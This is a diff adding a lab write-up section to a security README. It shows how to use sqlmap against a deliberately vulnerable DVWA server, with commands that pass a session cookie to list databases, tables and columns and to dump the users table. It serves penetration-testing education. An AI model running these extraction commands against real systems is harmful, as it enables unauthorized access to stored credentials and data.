@@ -115,4 +115,46 @@ Burp Suite is a popular web application security testing tool used for identifyi
 
 ![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/43ad8d1e-0f6d-416a-a3e9-5b2bc0eb4d72)
 
+## 4. Database Assessment
+
+### > SQLMAP
+
+SQLMAP is a powerful open-source penetration testing tool designed for detecting and exploiting SQL injection vulnerabilities in web applications. Developed in Python, it automates the process of identifying and exploiting database vulnerabilities by leveraging a wide range of techniques. SQLMAP supports various database management systems, including MySQL, Oracle, PostgreSQL, and Microsoft SQL Server.
+
+> SQL injection is a cybersecurity vulnerability where attackers insert malicious SQL code into input fields, tricking a database into executing unintended commands. If a web application doesn't properly validate and sanitize user inputs, attackers can manipulate SQL queries, potentially gaining unauthorized access to data, modifying databases, or executing other harmful actions.
+
+For this Demonstration Metasploitable DVWA Server has been hosted and in the SQL Injection Field We are going to extract the entire Database Table entries with the current cookies logined as admin/password credentials.
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/2d479030-3e2e-498c-84e7-a67d72b23538)
+
+In this webpage we got one user credential with the help of that we can able to retrieve the database table.
+
+`sqlmap -u "http://10.11.137.86/dvwa/vulnerabilities/sqli/?id=3&Submit=Submit#" --cookie="PHPSESSID=ac729f0d20984f5bfb92e6ccb58be7c4; security=low"`
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/6287221e-249b-4c5d-a563-6d22878ccd30)
+
+PHPSESSID and Security can be retrieved by inspecting the webpage and navigate to Storage> Cookies
+
+Getting the total database tables for the website:
+
+`sqlmap -u "http://10.11.137.86/dvwa/vulnerabilities/sqli/?id=3&Submit=Submit#" --cookie="PHPSESSID=ac729f0d20984f5bfb92e6ccb58be7c4; security=low" --dbs`
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/7b5dfd4a-4910-427f-b5a4-a89e21fdce23)
+
+`--dbs` flag Denotes all the Databases in the server.
+
+`sqlmap -u "http://10.11.137.86/dvwa/vulnerabilities/sqli/?id=3&Submit=Submit#" --cookie="PHPSESSID=ac729f0d20984f5bfb92e6ccb58be7c4; security=low" -D dvwa --tables`
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/6d6f4eb2-9a5f-4194-8404-8b3d3c1b19cc)
+
+`sqlmap -u "http://10.11.137.86/dvwa/vulnerabilities/sqli/?id=3&Submit=Submit#" --cookie="PHPSESSID=ac729f0d20984f5bfb92e6ccb58be7c4; security=low" -D dvwa -T users --columns`
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/ad823632-77d8-4aef-9632-1a457f4e9891)
+
+`sqlmap -u "http://10.11.137.86/dvwa/vulnerabilities/sqli/?id=3&Submit=Submit#" --cookie="PHPSESSID=ac729f0d20984f5bfb92e6ccb58be7c4; security=low" -D dvwa -T users --dump`
+
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/5964ce5c-0889-448a-bad7-32e4841a9a65)
+![image](https://github.com/giridharan-6701/Cyber-Security-Lab/assets/94190302/5818383d-98b2-4c78-8066-c713696cca3a)
+
+
 
